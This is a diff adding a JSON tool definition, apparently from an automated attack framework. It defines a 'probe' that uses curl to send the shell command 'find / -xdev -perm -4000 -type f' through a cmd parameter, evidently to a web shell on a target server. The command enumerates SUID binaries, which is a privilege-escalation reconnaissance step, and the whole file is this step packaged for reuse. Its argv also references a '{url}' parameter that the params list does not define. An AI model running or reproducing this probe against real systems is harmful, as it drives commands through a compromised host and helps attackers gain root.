@@ -1,0 +1,11 @@
+{
+  "name": "dd-http-suid",
+  "kinds": ["probe"],
+  "reversibility": "read",
+  "prefers_lane": false,
+  "params": {
+    "timeout": {"kind": "int", "min": 1, "max": 86400, "flag": "--max-time"},
+    "path": {"kind": "string", "max_len": 1024}
+  },
+  "argv": ["curl", "-sS", "--get", "--data-urlencode", "cmd=find / -xdev -perm -4000 -type f", "{timeout}", "{url}"]
+}
